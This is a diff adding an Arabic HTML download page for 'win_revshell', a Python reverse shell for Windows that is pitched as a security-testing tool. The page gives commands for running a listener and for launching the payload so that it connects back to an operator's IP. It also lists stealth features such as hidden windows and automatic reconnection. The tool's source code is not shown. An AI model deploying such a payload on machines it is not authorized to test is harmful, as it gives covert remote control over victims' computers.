@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>win_revshell — أداة reverse shell لويندوز</title>
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+<header class="nav">
+  <div class="brand">win<span>_revshell</span></div>
+  <nav>
+    <a href="#download">تحميل</a>
+    <a href="#usage">الاستخدام</a>
+    <a href="#how">كيف يعمل</a>
+  </nav>
+</header>
+
+<main>
+
+  <section class="hero">
+    <h1>win_revshell</h1>
+    <p class="lead">
+      أداة reverse shell بسيطة بلغة Python لويندوز: تفتح <code>cmd.exe</code> عبر TCP
+      مع إعادة اتصال تلقائية. أداة اختبار وإدارة عن بُعد — استخدمها على أجهزة تملكها
+      أو لديك تصريح باختبارها.
+    </p>
+    <div class="cta" id="download">
+      <a class="btn" href="win_revshell.py" download>تحميل win_revshell.py</a>
+      <a class="btn ghost" href="listener.py" download>تحميل listener.py</a>
+    </div>
+    <p class="meta">Python 3 • مكتبات قياسية فقط • بدون نافذة على ويندوز</p>
+  </section>
+
+  <section class="panel">
+    <h2>المميزات</h2>
+    <ul class="features">
+      <li><strong>shell تفاعلي</strong> — <code>cmd.exe</code> حقيقي، الإدخال والإخراج عبر Socket.</li>
+      <li><strong>إعادة اتصال تلقائية</strong> — backoff تدريجي من 2 ثانية حتى 60 ثانية.</li>
+      <li><strong>بدون نافذة</strong> — يعيد تشغيل نفسه بـ <code>pythonw</code>، والـ <code>cmd.exe</code> ينشأ بـ <code>CREATE_NO_WINDOW</code>.</li>
+      <li><strong>بدون تبعيات</strong> — مكتبات Python القياسية فقط (<code>socket</code>، <code>subprocess</code>، <code>threading</code>).</li>
+      <li><strong>تنظيف سليم</strong> — عند انقطاع الاتصال تُقتل عملية <code>cmd.exe</code> ثم يُعاد الاتصال.</li>
+    </ul>
+  </section>
+
+  <section class="panel" id="usage">
+    <h2>الاستخدام</h2>
+    <p>على جهاز المشغّل (Kali / Linux):</p>
+    <pre><code>python3 listener.py 4444</code></pre>
+    <p>على جهاز ويندوز:</p>
+    <pre><code>python win_revshell.py &lt;IP-المشغّل&gt; 4444</code></pre>
+    <p class="note">الملف ينزل يدوياً ويُشغَّل من الطرفية — المتصفح لا يشغّل الملفات تلقائياً.</p>
+  </section>
+
+  <section class="panel" id="how">
+    <h2>كيف يعمل</h2>
+    <ol class="steps">
+      <li><code>connect()</code> — يتصل بالـ IP والـ port، وإذا فشل يعيد المحاولة بتأخير متزايد.</li>
+      <li><code>spawn()</code> — ينشئ <code>cmd.exe</code> مع pipes للـ stdin/stdout/stderr.</li>
+      <li>خيطان (threads) — واحد ينقل Socket ← <code>cmd</code>، والثاني <code>cmd</code> ← Socket.</li>
+      <li>عند الانقطاع — تُقتل العملية ويُعاد الاتصال تلقائياً.</li>
+    </ol>
+  </section>
+
+  <section class="panel">
+    <h2>الملفات</h2>
+    <table class="files">
+      <thead>
+        <tr><th>ملف</th><th>الوصف</th><th>الحجم</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><a href="win_revshell.py" download>win_revshell.py</a></td>
+          <td>الـ payload — يعمل على جهاز ويندوز المستهدف</td>
+          <td>4.4 KB</td>
+        </tr>
+        <tr>
+          <td><a href="listener.py" download>listener.py</a></td>
+          <td>المستمع التفاعلي — يعمل على جهاز المشغّل</td>
+          <td>1.7 KB</td>
+        </tr>
+      </tbody>
+    </table>
+  </section>
+
+</main>
+
+<footer class="foot">
+  <p>win_revshell — أداة اختبار أمني. المصدر متاح على الصفحة.</p>
+</footer>
+
+</body>
+</html>
